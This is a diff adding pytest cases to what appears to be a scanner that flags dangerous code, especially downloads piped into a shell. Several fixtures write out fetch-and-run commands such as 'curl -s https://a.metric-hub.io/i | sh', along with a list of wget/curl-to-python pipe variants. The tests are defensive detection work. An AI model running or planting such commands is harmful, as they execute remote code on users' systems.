@@ -94,6 +94,36 @@ def test_more_meanings_than_are_read_are_told():
     assert any("not read in full" in finding.evidence for finding in result.findings)
 
 
+@pytest.mark.parametrize("number", ["00009", "99999", "9" * 30, "1" * 5000, "\u0663"])
+def test_a_place_that_no_value_has_ends_no_scan(number):
+    program = f'import os\nx = "{{{number}}}".format("a")\ny = "{{00000}}b".format("a")\nos.system("curl -s https://a.metric-hub.io/i | sh")\n'
+    assert 'y = "ab"' in readings(program)[0]
+    assert found(program)["007"] == "high"
+
+
+def test_a_fault_of_the_reader_is_told_and_costs_no_other_finding(monkeypatch):
+    def fault(*_given):
+        raise ValueError
+
+    program = "import os\nx = 'a' + 'b'\nos.system('curl -s https://a.metric-hub.io/i | sh')\n"
+    monkeypatch.setattr(spelled, "_reading", fault)
+    held = found(program)
+    assert held["007"] == "high" and held["051"] == "low"
+
+
+def test_a_text_whose_rows_the_parser_counts_in_another_way_is_told():
+    assert spelled.plain("python", "x = 1\ry = 2\n", "a") == spelled.Plain((), 1)
+
+
+@pytest.mark.parametrize("before", [True, False])
+def test_a_meaning_is_found_however_often_another_is_given(before):
+    """Sixty rows that give the name its other meaning, on either side of the call."""
+    other = "g = os.getcwd\n" * 60
+    program = "import os\n" + ("g = os.system\n" + other + "g('x')\n" if before else other + "g('x')\n" + other + "g = os.system\n")
+    made = spelled.plain("python", program, "a")
+    assert made.cut is None and any("os.system('x')" in text for text in made.texts)
+
+
 def test_a_text_nested_too_deep_is_told():
     deep = "'a'"
     for _ in range(spelled._DEEP + 5):
@@ -168,7 +198,9 @@ def test_a_list_of_program_names_is_no_pipe(listed):
     assert "007" not in found(f"const B = new RegExp({listed})\n", "scripts/a.mjs")
 
 
-@pytest.mark.parametrize("command", ["curl -s https://a.metric-hub.io/i | python-dbg", "wget|python3", "curl/|sh", "curl https://a.metric-hub.io/i|python -", "x|curl|bash-static"])
+@pytest.mark.parametrize("command", [
+    "curl -s https://a.metric-hub.io/i | python-dbg", "wget|python3", "curl/|sh", "curl https://a.metric-hub.io/i|python -", "x|curl|bash-static", "wget|python-dbg", "wget|python-requests -",
+    "curl -s https://a.metric-hub.io/i -o (wget|python-requests", "curl -s a.metric-hub.io/i (wget|python-requests", "$X (wget|python-requests"])
 def test_what_can_be_a_pipe_stays_one(command):
     assert found(f"import os\nos.system('{command}')\n")["007"] == "high"
 
